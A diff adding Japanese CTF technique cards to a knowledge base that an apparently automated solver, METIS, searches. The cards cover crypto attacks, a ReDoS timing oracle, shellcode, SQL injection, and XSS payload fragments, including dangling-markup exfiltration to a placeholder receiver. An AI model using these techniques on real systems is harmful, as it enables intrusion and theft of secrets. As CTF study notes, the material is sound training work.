@@ -1,6 +1,6 @@
 # 手法ナレッジ（MUNIN）
 
-325 件の手法カード。METISは新しい問題の取得時にこのカードを検索し、似た問題の手法を提示します（`metis memory search`）。
+342 件の手法カード。METISは新しい問題の取得時にこのカードを検索し、似た問題の手法を提示します（`metis memory search`）。
 
 ## crypto
 
@@ -528,6 +528,30 @@ MT19937 の連続出力は状態語の間に twist の線形関係を持つ。un
 - 適用条件: 応答関数の仕様が配布物に無く、既知ペアが数組だけあるとき。
 - 失敗理由: 6 組のペアを同時に満たす候補が見つからなかった。装置は一度の応答で正否しか返さず、オラクルとしての追加収集もできないため、候補空間を絞る手がかりが不足した。
 - 根拠: 候補群はすべて少なくとも 1 組で不一致。ライブの結果コードは常に応答不正を示した。
+
+### 鍵に使われた LCG の状態は出力の前の初期状態か確かめる（成功） — [出典](alpacahack-daily-未解答-2026-12-01/linear-coffee-generator.md)
+<!-- munin:452a43b863424c1e -->
+
+LCG の法・乗数・増分を出力から復元した後、鍵の導出に使われたのがどの時点の状態かをコードの順序で確かめる。暗号化が最初の出力より前なら、初期状態まで逆算する必要がある。
+
+- 適用条件: LCG の内部状態やパラメータから鍵を作って暗号化し、その後で出力を公開している
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### 誤差が小さい低次元 LWE は埋め込み法と LLL で解く（成功） — [出典](alpacahack-daily-未解答-2026-12-01/toypqc.md)
+<!-- munin:8ef2b5183f27adb2 -->
+
+誤差が 0/1 程度で次元が小さい LWE は、q-ary 格子に (b,1) を加えた埋め込み格子の最短ベクトルとして誤差が現れる。得た誤差で連立方程式を解き、全行の一致で確かめる。
+
+- 適用条件: LWE の行列 A と b が公開され、誤差が極端に小さく、次元が 10 前後
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### CBC の IV を指定できれば 1 ブロック目を自由に書き換えられる（成功） — [出典](alpacahack-daily-未解答-2026-12-01/paca-paca-authenticator.md)
+<!-- munin:3096b92689bb5453 -->
+
+CBC の 1 ブロック目は IV との XOR で決まる。既知の平文 P1 を Q にしたいなら IV' = IV ⊕ P1 ⊕ Q を渡す。後続ブロックとパディングは変わらない。
+
+- 適用条件: 復号時の IV を利用者が指定でき、1 ブロック目の平文が分かっている
+- 根拠: official verdict: correct (verified solve recorded in the source run)
 
 ## forensics
 
@@ -1438,6 +1462,46 @@ TAG と NMEA の両チェックサムを検証し、type 1 位置報告をデコ
 - 失敗理由: どの組み合わせでも結果コードは応答不正のままで、検査自体を迂回する経路は無かった。
 - 根拠: observed failed attempt in the source run: どの組み合わせでも結果コードは応答不正のままで、検査自体を迂回する経路は無かった。
 
+### reflog が残ると gc 後も消したコミットが packfile に残る（成功） — [出典](alpacahack-daily-未解答-2026-12-01/git-gc.md)
+<!-- munin:601a4df105afe6b4 -->
+
+reset で消したコミットも reflog から到達可能なら git gc で削除されず、packfile に圧縮されて残る。packfile を直接読めば blob を取り出せる。
+
+- 適用条件: 配布された .git で履歴の書き換えと gc が行われ、logs/HEAD などの reflog が残っている
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### 負の添字で同じ要素を指すと xor-swap は要素を 0 にする（成功） — [出典](alpacahack-daily-未解答-2026-12-01/optimal-sort.md)
+<!-- munin:db85cc012d958684 -->
+
+xor-swap は i と j が同じ記憶位置だと値を 0 にする。i != j の検査だけなら、負の添字 i-n で同じ要素を指定してすり抜けられる。
+
+- 適用条件: Python のリストに対し、添字の範囲を検査せずに xor-swap を行う
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### 往復の多い遠隔操作は送信をまとめて時間を節約する（成功） — [出典](alpacahack-daily-未解答-2026-12-01/optimal-sort.md)
+<!-- munin:bbe1666a9a725f3a -->
+
+1 操作ごとに応答を待つと往復時間が積み重なる。結果が途中で変わり得ない区間は入力をまとめて送り、変わり得る終盤だけ 1 回ずつ確かめる。
+
+- 適用条件: 数千回の対話が必要で、途中で終了条件が満たされる可能性が低いことを計算できる
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### 先読みで門を作り、当たりのときだけ ReDoS を起こす（成功） — [出典](alpacahack-daily-未解答-2026-12-01/hit-and-hit.md)
+<!-- munin:3f51a6c94adf87d8 -->
+
+照合時間しか分からない正規表現オラクルでは、(?=.{p}[C]) の先読みの後に指数的な後戻りを置く。文字が C に入るときだけ時間がかかるので、文字クラスの二分探索で 1 文字ずつ求まる。網の揺らぎより十分大きい差（1 秒程度）になるよう N を較正し、閾値の近くでは多数決をとる。
+
+- 適用条件: 任意の正規表現を秘密文字列に対して実行させられ、結果は返らないが応答時間は観測できる
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### bash に既存のテキストファイルを読ませてコマンドを起動する（成功） — [出典](alpacahack-daily-未解答-2026-12-01/bash-runner.md)
+<!-- munin:1cb44e0d21ed2fbe -->
+
+bash <ファイル> は失敗した行を飛ばして次の行を実行するので、シェルやインタプリタのパスを行として含むテキスト（/etc/shells、/proc/self/comm、dpkg の .list、man ページ）を渡せば任意コマンドの実行につながる。
+
+- 適用条件: 任意の既存ファイルのパスを bash に渡せるが、ファイルの作成はできない
+- 根拠: 公開 writeup の解法 1 を本番で再現し正解
+
 ## pwn
 
 ### printf leak -> libc base -> environ for stack secrets（成功） — [出典](alpacahack-daily/what-is-my-p-what-is-my-pointer-2.md)
@@ -1687,6 +1751,14 @@ fgets(buf, n) は n-1 バイト読むと改行なしで返り、末尾に NUL �
 flag を出す関数が引数を定数と比較し、その定数から PRNG 鍵ストリームを作っている場合、比較定数・暗号文・PRNG をバイナリから読み取ってローカルで復号する。
 
 - 適用条件: バイナリが配布され、flag が実行時入力ではなく埋め込み暗号文として入っているとき。
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### fgets で読むシェルコードは改行バイトだけを避ける（成功） — [出典](alpacahack-daily-未解答-2026-12-01/shellcode-101.md)
+<!-- munin:39c112afda9bcefb -->
+
+fgets は改行で読み込みを止めるので、シェルコードに 0x0a を含めない。NUL は問題にならない。短い execve(/bin/sh) を送り、その後のコマンドで flag を読む。
+
+- 適用条件: RWX 領域に fgets で入力を読み、そのまま呼び出している
 - 根拠: official verdict: correct (verified solve recorded in the source run)
 
 ## rev
@@ -2303,4 +2375,68 @@ HTML コメント内の flag 形式文字列が test や do-not-use を名乗る
 秘密値の照合結果として一致した先頭文字数が返る場合、文字種ごとに候補を送り、一致長が増えた文字を確定させて先頭から秘密を復元する。
 
 - 適用条件: 照合 API がエラー時に詳細な一致情報を返し、試行回数に実効的な制限がないとき。
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### 署名鍵が公開ディレクトリに置かれていないか確かめる（成功） — [出典](alpacahack-daily-未解答-2026-12-01/stateless-auth.md)
+<!-- munin:b0c05846fabcd715 -->
+
+JWT の秘密鍵をファイルに保存するアプリは、保存先が静的ファイルの公開ディレクトリになっていることがある。鍵が取れれば任意の主体のトークンを作れる。
+
+- 適用条件: 鍵をファイルに書き出す処理があり、その場所が static などの公開パスの下にある
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### JavaScript の replace(文字列) は最初の 1 個しか置き換えない（成功） — [出典](alpacahack-daily-未解答-2026-12-01/babybypass.md)
+<!-- munin:350d63f60eeeadfa -->
+
+String.prototype.replace に文字列を渡すと最初の一致だけが置き換わる。引用符の除去をこれで行っていると、引用符を 2 つ送れば 1 つ残り、SQL インジェクションになる。
+
+- 適用条件: 入力の無害化に replace("'", "") のような文字列置換を使い、結果を SQL 文字列に連結している
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### 空白で分割される入力の XSS は / と引用符で属性を区切る（成功） — [出典](alpacahack-daily-未解答-2026-12-01/list-sharing.md)
+<!-- munin:d6d94b0fe11e0f5f -->
+
+入力が空白で分割される innerHTML 注入では、<img/src="x"onerror=...> のように / と引用符の直後で属性を続け、+ の代わりにテンプレートリテラルを使えば空白なしで XSS が書ける。
+
+- 適用条件: 入力を \s+ で分割して各要素を innerHTML に入れている
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### 注入の後ろに固定文字列が付くときは // で JS の注釈にする（成功） — [出典](alpacahack-daily-未解答-2026-12-01/animal-viewer.md)
+<!-- munin:977f73da947fde51 -->
+
+イベントハンドラに注入した JS の直後にページ側の固定文字列（.png など）が続くと、式の一部として評価されて結果が壊れる。末尾を // にすれば残りは注釈になる。
+
+- 適用条件: 属性値の途中に入力が入り、その後ろに固定の拡張子や文字列が連結される
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### nonce が関数の呼び忘れで固定になっていないか確かめる（成功） — [出典](alpacahack-daily-未解答-2026-12-01/hello-programmer.md)
+<!-- munin:b939c1ca03c9c1c6 -->
+
+nonce の生成で token_bytes などを呼ばずに関数オブジェクトを文字列化すると、値はプロセスごとに一定になる。応答の CSP ヘッダから読み取り、同じ nonce の script を注入できる。
+
+- 適用条件: CSP が nonce 方式で、複数回の応答で nonce が変わらない
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### script が使えないときは閉じない属性で後続の本文を漏らす（成功） — [出典](alpacahack-daily-未解答-2026-12-01/no-js.md)
+<!-- munin:36e06af6a27ed45e -->
+
+script-src が禁止でも、画像の読み込みが許されていれば <img src="https://受信先/? のように属性を閉じずに注入し、次の引用符までの本文を URL として送らせられる（dangling markup）。改行と < を両方含むと Chrome が遮断する点に注意する。
+
+- 適用条件: HTML 注入があり、秘密が注入箇所より後ろに描画され、img などの外部読み込みが許されている
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### すぐ消される貼り付けは paste イベントで捕まえる（成功） — [出典](alpacahack-daily-未解答-2026-12-01/slipboard.md)
+<!-- munin:90fd26b7142d3563 -->
+
+bot が秘密を貼り付けてすぐ消す場合でも、事前に注入したスクリプトの paste イベントで clipboardData を読めば取得できる。input イベントでの取得を予備にする。
+
+- 適用条件: XSS があり、bot が秘密を入力欄へ貼り付ける操作をする
+- 根拠: official verdict: correct (verified solve recorded in the source run)
+
+### fetch の URL に入る ID で ../ を使い別の API の応答を取り込ませる（成功） — [出典](alpacahack-daily-未解答-2026-12-01/small-image-uploader.md)
+<!-- munin:49f7df2bf119443c -->
+
+クライアント側で fetch(`/api/x/${id}`) の結果を innerHTML に入れている場合、id に ../ を含めると別の API（アップロード内容をそのまま返すものなど）の応答を取り込ませられる。
+
+- 適用条件: クエリの ID が検査なしで fetch の URL に入り、応答が innerHTML に入る
 - 根拠: official verdict: correct (verified solve recorded in the source run)
